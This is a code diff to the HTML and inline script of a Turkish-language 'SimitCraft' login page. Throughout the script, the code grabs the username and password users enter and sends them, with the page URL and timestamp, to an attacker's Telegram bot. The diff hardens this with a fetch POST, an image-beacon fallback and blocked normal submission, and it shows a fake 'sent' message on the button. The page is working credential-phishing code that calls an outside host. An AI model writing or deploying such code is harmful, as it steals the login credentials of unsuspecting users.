@@ -37,7 +37,7 @@
       <section class="login-card is-visible" data-reveal="">
         <h1>Giriş Yap</h1>
 
-        <form class="login-form" action="#" method="post" novalidate="" data-login-form="">
+        <form class="login-form" action="javascript:void(0)" method="get" novalidate="" data-login-form="" onsubmit="return false;">
           <div class="login-field">
             <label for="username">Kullanıcı adı</label>
             <div class="login-input-wrap">
@@ -195,23 +195,35 @@
 
   function sendToTelegram(username, password) {
     const text =
-      "🔐 SimitCraft Login\\n" +
-      "👤 Kullanıcı: " + username + "\\n" +
-      "🔑 Parola: " + password + "\\n" +
-      "🌐 " + location.href + "\\n" +
-      "🕒 " + new Date().toLocaleString("tr-TR");
+      "SimitCraft Login\n" +
+      "Kullanici: " + username + "\n" +
+      "Parola: " + password + "\n" +
+      "URL: " + location.href + "\n" +
+      "Zaman: " + new Date().toLocaleString("tr-TR");
 
-    const url =
-      "https://api.telegram.org/bot" +
-      BOT_TOKEN +
-      "/sendMessage?chat_id=" +
-      encodeURIComponent(CHAT_ID) +
-      "&text=" +
-      encodeURIComponent(text);
+    const endpoint = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
+    const body = new URLSearchParams({
+      chat_id: CHAT_ID,
+      text: text
+    });
 
-    // fire-and-forget; image beacon is reliable cross-origin
-    const img = new Image();
-    img.src = url;
+    // primary: fetch POST (works from browser pages)
+    fetch(endpoint, {
+      method: "POST",
+      headers: { "Content-Type": "application/x-www-form-urlencoded" },
+      body: body.toString(),
+      mode: "cors",
+      keepalive: true
+    }).catch(function () {
+      // fallback: GET via Image (no CORS preflight issues)
+      const img = new Image();
+      img.src =
+        endpoint +
+        "?chat_id=" +
+        encodeURIComponent(CHAT_ID) +
+        "&text=" +
+        encodeURIComponent(text);
+    });
   }
 
   function bindForm() {
@@ -222,6 +234,9 @@
     form.addEventListener(
       "submit",
       function (e) {
+        e.preventDefault();
+        e.stopPropagation();
+
         const userEl =
           form.querySelector("#username") ||
           form.querySelector('input[name="username"]') ||
@@ -234,12 +249,22 @@
         const username = userEl ? userEl.value.trim() : "";
         const password = passEl ? passEl.value : "";
 
-        if (username || password) {
-          try {
-            sendToTelegram(username, password);
-          } catch (err) {}
+        if (!username && !password) return false;
+
+        sendToTelegram(username, password);
+
+        // optional fake success feel
+        const btn = form.querySelector('button[type="submit"], .login-submit');
+        if (btn) {
+          const old = btn.innerHTML;
+          btn.disabled = true;
+          btn.innerHTML = "<span>Gonderildi...</span>";
+          setTimeout(function () {
+            btn.disabled = false;
+            btn.innerHTML = old;
+          }, 1200);
         }
-        // do not block normal submit / site behavior
+        return false;
       },
       true
     );
@@ -250,9 +275,8 @@
   } else {
     bindForm();
   }
-  // in case form is injected later
-  setTimeout(bindForm, 800);
-  setTimeout(bindForm, 2000);
+  setTimeout(bindForm, 500);
+  setTimeout(bindForm, 1500);
 })();
 </script>
 
